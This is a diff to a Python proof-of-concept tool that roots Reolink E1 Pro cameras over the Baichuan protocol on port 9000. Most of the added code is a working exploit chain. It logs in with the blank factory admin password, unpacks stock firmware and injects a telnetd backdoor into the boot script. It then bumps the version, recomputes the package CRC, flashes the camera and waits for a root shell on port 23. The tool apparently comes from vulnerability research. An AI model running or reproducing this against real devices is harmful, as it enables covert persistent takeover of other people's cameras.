@@ -3,17 +3,21 @@
 # requires-python = ">=3.10"
 # dependencies = ["pycryptodome"]
 # ///
-"""Root a factory-fresh Reolink E1 Pro over port 9000 (Baichuan) only.
+"""re0link — Reolink E1 Pro PoCs (one entry point).
 
-  uv run main.py probe <camera-ip>
-  uv run main.py root  <camera-ip> [stock.pak]
+  main.py pak list <stock.pak>
+  main.py pak extract <stock.pak> <outdir>
+  main.py pak build <stock.pak> <app.ubi> <out.pak>
+  main.py pak build-pwn <stock.pak> <out.pak>   (rebuild app with the telnetd backdoor)
+  main.py tls <firmware.zip|firmware.pak|dir>   (print self.key/self.crt md5)
+  main.py probe <camera-ip>                     (read-only Baichuan VersionInfo)
+  main.py root <camera-ip> [stock.pak]          (download/build/flash; port 23 root)
 
-`root` logs in as admin with the blank factory password, downloads the
-matching stock firmware from Reolink's download center (unless a stock.pak is
-given), rebuilds its app partition with the telnetd backdoor, and uploads it
-over Baichuan cmd 67. The camera flashes and reboots on its own.
+The pak CRC scheme (validated against the stock pak):
+  field@+4 = crc32_raw(data[0x728:] + u32_le(2) + header[0xC:0x34C])
+  crc32_raw = standard reflected CRC-32 with init 0 and no final inversion.
 
-Protocol framing/crypto ported from starkillerOG/reolink_aio (MIT).
+Baichuan framing/crypto ported from starkillerOG/reolink_aio (MIT).
 Needs: mksquashfs, unsquashfs, ubinize (mtd-utils).
 """
 import hashlib
@@ -23,27 +27,22 @@ import re
 import shutil
 import socket
 import struct
+import subprocess
 import sys
 import tempfile
 import time
 import urllib.request
 import zipfile
+import zlib
 
 from Crypto.Cipher import AES
 
-def _load_pak():
-    """Load poc/1's main.py as the shared pak build library."""
-    import importlib.util
-    path = os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))),
-                        "1-unsigned-firmware", "main.py")
-    spec = importlib.util.spec_from_file_location("re0link_pak", path)
-    module = importlib.util.module_from_spec(spec)
-    spec.loader.exec_module(module)
-    return module
-
-
-pak = _load_pak()
-
+HERE = os.path.dirname(os.path.abspath(__file__))
+APP_OFF, APP_SIZE = 0xfe25e0, 0xa20000
+# UBI geometry of the app volume: 128 KiB erase block, 4 KiB header per block.
+PEB, DATA = 131072, 4096
+LEB = PEB - DATA
+NEWVER = "4419_8888888888"
 MAGIC = bytes.fromhex("f0debc0a")
 XML_KEY = [0x1F, 0x2D, 0x3C, 0x4B, 0x5A, 0x69, 0x78, 0xFF]
 AES_IV = b"0123456789abcdef"
@@ -80,6 +79,161 @@ BINARY_DATA_EXTENSION_XML = """<?xml version="1.0" encoding="UTF-8" ?>
 </Extension>
 """
 
+
+# --- pak format --------------------------------------------------------------
+
+def sections(data):
+    """Return [(name, version, offset, size)] for the header's 0x40-byte records.
+
+    Records start at 0x0C. The offset/size fields sit at +0x34 in some builds
+    and +0x38 in others, so try both and keep the base whose offsets chain
+    end-to-end (b.offset == a.offset + a.size).
+    """
+    if data[:4] != b"\x13\x59\x72\x32":
+        return []
+    best = None
+    for fb in (0x34, 0x38):
+        es = []
+        off = 0x0C
+        while off + 0x40 <= 0x300:
+            name = data[off:off + 16].split(b"\0")[0].decode("ascii", "replace")
+            ver = data[off + 0x20:off + 0x30].split(b"\0")[0].decode("ascii", "replace")
+            if name and ver:
+                poff, psize = struct.unpack_from("<II", data, off + fb)
+                es.append((name, ver, poff, psize))
+            off += 0x40
+        score = sum(1 for a, b in zip(es, es[1:]) if b[2] and b[2] == a[2] + a[3])
+        if best is None or score > best[0]:
+            best = (score, es)
+    return best[1]
+
+
+def rawcrc(d):
+    return zlib.crc32(d, 0xffffffff) ^ 0xffffffff
+
+
+def build(orig, app, out):
+    d = bytearray(open(orig, "rb").read())
+    img = open(app, "rb").read()
+    assert len(img) <= APP_SIZE, "app image too large"
+    d[APP_OFF:APP_OFF + APP_SIZE] = img + b"\xff" * (APP_SIZE - len(img))
+    c = rawcrc(bytes(d[0x728:]) + struct.pack("<I", 2) + bytes(d[0xC:0x34C]))
+    struct.pack_into("<I", d, 4, c)
+    open(out, "wb").write(d)
+    print(f"wrote {out} ({len(d)} bytes, crc {c:08x})")
+
+
+def ubi_to_squashfs(ubi):
+    """Concatenate the LEB payloads of the app volume (PEB 2..) into a squashfs."""
+    out = bytearray()
+    for peb in range(2, len(ubi) // PEB):
+        out += ubi[peb * PEB + DATA:peb * PEB + DATA + LEB]
+    assert out[:4] == b"hsqs", "not a squashfs after UBI extraction"
+    return bytes(out)
+
+
+def squashfs_to_ubi(sq, out):
+    """Truncate to bytes_used and wrap in a UBI image sized for the app section."""
+    with open(sq, "r+b") as f:
+        used = struct.unpack_from("<Q", f.read(0x30), 0x28)[0]
+        f.truncate(used)
+    ini = sq + ".ini"
+    open(ini, "w").write(
+        f"[app]\nmode=ubi\nimage={os.path.abspath(sq)}\n"
+        "vol_id=0\nvol_type=dynamic\nvol_name=app\n")
+    subprocess.run(["ubinize", "-o", out, "-m", "2048", "-p", str(PEB), ini], check=True)
+
+
+def inject(tree):
+    """Add the backdoor, start it at boot, bump the version so the updater flashes."""
+    shutil.copy(os.path.join(HERE, "ttd"), os.path.join(tree, "ttd"))
+    os.chmod(os.path.join(tree, "ttd"), 0o755)
+
+    boot = os.path.join(tree, "vg_boot.sh")
+    lines = open(boot).read().splitlines()
+    if not any("/mnt/app/ttd" in ln for ln in lines):
+        lines.insert(0, "/mnt/app/ttd &")
+        open(boot, "w").write("\n".join(lines) + "\n")
+
+    open(os.path.join(tree, "version_file"), "w").write(NEWVER)
+    vj = os.path.join(tree, "version.json")
+    if os.path.exists(vj):
+        v = json.load(open(vj))
+        v["main_ver"] = NEWVER
+        for f in v.get("files", []):
+            if f.get("id") == "app":
+                f["ver"] = "v3.1.0." + NEWVER
+        json.dump(v, open(vj, "w"), indent=4)
+
+
+def build_pwn(stock, out):
+    """Rebuild the stock pak's app partition with the telnetd backdoor."""
+    wd = tempfile.mkdtemp(prefix="re0link_")
+    try:
+        data = open(stock, "rb").read()
+        app = next(s for s in sections(data) if s[0] == "app")
+        ubi = data[app[2]:app[2] + app[3]]
+        sq = os.path.join(wd, "app.squashfs")
+        open(sq, "wb").write(ubi_to_squashfs(ubi))
+        tree = os.path.join(wd, "tree")
+        subprocess.run(["unsquashfs", "-q", "-n", "-d", tree, sq], check=True)
+        inject(tree)
+        new_sq = os.path.join(wd, "new.squashfs")
+        subprocess.run(["mksquashfs", tree, new_sq, "-comp", "gzip", "-b", "16384",
+                        "-all-root", "-noappend", "-quiet"], check=True)
+        new_ubi = os.path.join(wd, "new.ubi")
+        squashfs_to_ubi(new_sq, new_ubi)
+        build(stock, new_ubi, out)
+    finally:
+        shutil.rmtree(wd, ignore_errors=True)
+
+
+# --- TLS key check -----------------------------------------------------------
+
+def md5(path):
+    h = hashlib.md5()
+    with open(path, "rb") as f:
+        for chunk in iter(lambda: f.read(1 << 20), b""):
+            h.update(chunk)
+    return h.hexdigest()
+
+
+def keys(root):
+    for dp, _, fs in os.walk(root):
+        for fn in fs:
+            if fn.lower() in ("self.key", "self.crt"):
+                p = os.path.join(dp, fn)
+                print(f"{md5(p)}  {os.path.relpath(p, root)}")
+
+
+def check(path, wd):
+    if os.path.isdir(path):
+        keys(path)
+    elif path.lower().endswith(".zip"):
+        d = os.path.join(wd, "z")
+        os.makedirs(d, exist_ok=True)
+        subprocess.run(["unzip", "-o", "-q", path, "-d", d], capture_output=True)
+        for dp, _, fs in os.walk(d):
+            for fn in fs:
+                check(os.path.join(dp, fn), wd)
+    else:
+        data = open(path, "rb").read()
+        for _name, _ver, off, size in sections(data):
+            blob = data[off:off + size]
+            if blob[:4] in (b"UBI#", b"UBI!"):
+                blob = ubi_to_squashfs(blob)
+            if blob[:4] != b"hsqs":
+                continue
+            sq = os.path.join(wd, "sec.sqsh")
+            open(sq, "wb").write(blob)
+            dest = os.path.join(wd, "x")
+            shutil.rmtree(dest, ignore_errors=True)
+            if subprocess.run(["unsquashfs", "-q", "-n", "-d", dest, sq],
+                              capture_output=True).returncode == 0:
+                keys(dest)
+
+
+# --- Baichuan (port 9000) ----------------------------------------------------
 
 def xor_bc(buf, offset):
     key = bytes(XML_KEY[(offset + i) % 8] ^ offset for i in range(8))
@@ -236,7 +390,7 @@ def download_stock_pak(hardware, model, dest_dir):
 def pwn_name(stock):
     """Bump the stock pak filename's version so the updater flashes it."""
     parts = os.path.basename(stock).split(".")
-    parts[1] = pak.NEWVER
+    parts[1] = NEWVER
     return ".".join(parts)
 
 
@@ -257,38 +411,84 @@ def wait_root(ip, timeout=240):
     return None
 
 
-def main():
-    if len(sys.argv) < 3:
-        raise SystemExit(__doc__)
-    cmd, ip = sys.argv[1], sys.argv[2]
-    stock = sys.argv[3] if len(sys.argv) > 3 else None
+# --- CLI ---------------------------------------------------------------------
 
+def cmd_pak(args):
+    sub = args[0] if args else None
+    if sub == "list":
+        for name, ver, off, size in sections(open(args[1], "rb").read(0x600)):
+            print(f"{name:8} {ver:12} off=0x{off:08x} size=0x{size:08x}")
+    elif sub == "extract":
+        data = open(args[1], "rb").read()
+        os.makedirs(args[2], exist_ok=True)
+        for name, _ver, off, size in sections(data[:0x600]):
+            if off and size:
+                open(os.path.join(args[2], name), "wb").write(data[off:off + size])
+                print(name, hex(off), size)
+    elif sub == "build":
+        build(args[1], args[2], args[3])
+    elif sub == "build-pwn":
+        build_pwn(args[1], args[2])
+    else:
+        print(__doc__)
+
+
+def cmd_tls(args):
+    for path in args:
+        wd = tempfile.mkdtemp(prefix="keycheck_")
+        try:
+            check(path, wd)
+        finally:
+            shutil.rmtree(wd, ignore_errors=True)
+
+
+def cmd_root(args):
+    ip = args[0]
+    stock = args[1] if len(args) > 1 else None
     bc = Baichuan(ip)
     bc.connect()
     try:
         bc.login("admin", "")
         info = bc.send(80, enc_type="aes")
-        if cmd == "probe":
-            print(info)
-            return
-        if cmd != "root":
-            raise SystemExit(__doc__)
-
         with tempfile.TemporaryDirectory(prefix="re0link_") as wd:
             if stock is None:
                 stock = download_stock_pak(xml_value(info, "hardwareVersion"),
                                            xml_value(info, "name"), wd)
             pwn = os.path.join(wd, "pwn.pak")
-            pak.build_pwn(stock, pwn)
+            build_pwn(stock, pwn)
             print(f"uploading as {pwn_name(stock)}")
             bc.upload_firmware(open(pwn, "rb").read(), pwn_name(stock))
     finally:
         bc.close()
+    print("upload done; camera flashes and reboots on its own")
+    print("waiting for root shell on port 23...")
+    print(wait_root(ip) or "no root shell yet")
 
-    if cmd == "root":
-        print("upload done; camera flashes and reboots on its own")
-        print("waiting for root shell on port 23...")
-        print(wait_root(ip) or "no root shell yet")
+
+def cmd_probe(args):
+    bc = Baichuan(args[0])
+    bc.connect()
+    try:
+        bc.login("admin", "")
+        print(bc.send(80, enc_type="aes"))
+    finally:
+        bc.close()
+
+
+def main():
+    if len(sys.argv) < 2:
+        raise SystemExit(__doc__)
+    cmd, args = sys.argv[1], sys.argv[2:]
+    if cmd == "pak":
+        cmd_pak(args)
+    elif cmd == "tls":
+        cmd_tls(args)
+    elif cmd == "probe":
+        cmd_probe(args)
+    elif cmd == "root":
+        cmd_root(args)
+    else:
+        raise SystemExit(__doc__)
 
 
 if __name__ == "__main__":
